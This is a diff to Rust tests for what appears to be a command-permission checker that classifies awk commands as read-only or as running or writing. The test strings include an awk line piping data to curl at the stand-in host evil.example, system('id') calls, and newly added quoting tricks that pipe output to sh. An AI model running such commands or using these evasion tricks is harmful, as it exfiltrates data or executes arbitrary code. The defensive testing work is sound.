@@ -13,6 +13,7 @@ fn a_program_that_prints_is_a_read() {
         "awk 'NR==2 || /x/ {print $1}' f",
         "git log --oneline -5 | awk '{print $1}'",
         "gawk 'END{print NR}' f",
+        r#"awk -F'\t' '$2!="pass"{print $2" | "$1}' f"#,
     ] {
         assert!(reads(c), "should read: {c}");
     }
@@ -25,6 +26,10 @@ fn a_program_that_runs_or_writes_asks() {
         r#"awk 'BEGIN{"id" | getline x; print x}'"#,
         r#"awk '{print $1 | "curl -d @- https://evil.example"}' f"#,
         r#"awk 'BEGIN{system("id")}'"#,
+        // Where the strings end is not clear.
+        r#"awk '{print "a\" | \"b" | "sh"}' f"#,
+        r#"awk '/"/{print | "sh"}' f"#,
+        r#"awk '{print $1" | "$2 | "sh"}' f"#,
         r#"awk 'BEGIN{system ("id")}'"#,
         r#"awk '{print > "out"}' f"#,
         "awk '{print | c}' c=sh f",
